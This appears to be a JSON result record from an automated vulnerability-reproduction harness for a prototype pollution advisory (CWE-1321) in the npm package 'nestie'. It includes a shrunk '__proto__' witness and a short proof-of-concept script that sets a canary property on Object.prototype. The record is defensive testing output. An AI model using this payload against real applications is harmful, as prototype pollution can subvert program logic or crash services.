@@ -1,0 +1,27 @@
+{
+  "cve_id": "abl_GHSA-m7rg-8wvq-846v",
+  "cwe": "CWE-1321",
+  "success": false,
+  "reason": "in-process witness rejected by authoritative oracle (oracle drift \u2014 investigate, do not swallow)",
+  "duration_s": 1.237692300001072,
+  "timed_out": false,
+  "exit_code": 0,
+  "stdout_tail": "DELTAPOV_PBT {\"found\":true,\"witness\":{\"key\":\"__proto__\",\"value\":\"\"},\"seed\":8821345,\"numShrinks\":2,\"numRuns\":1}\n",
+  "stderr_tail": "",
+  "failure_class": "pbt_witness_oracle_mismatch",
+  "extra": {
+    "reason_code": "witness_oracle_mismatch",
+    "witness": {
+      "found": true,
+      "witness": {
+        "key": "__proto__",
+        "value": ""
+      },
+      "seed": 8821345,
+      "numShrinks": 2,
+      "numRuns": 1
+    },
+    "backend": "pbt",
+    "pov": "// Deterministic PoV (PBT backend) for CWE-1321 \u2014 key='__proto__', proto_pollution_unflatten.\n// Rendered from the shrunk witness; no LLM, no random seed. Run: node pov.js\nconst mod = require(\"nestie\");\nconst target = mod;\ntry { target({ [\"__proto__._dt_pov_canary\"]: true }); } catch (e) {}\nif (({})._dt_pov_canary === true) console.log(\"DELTAPOV_TRIGGERED\");\nelse console.log(\"no_trigger\");\n"
+  }
+}
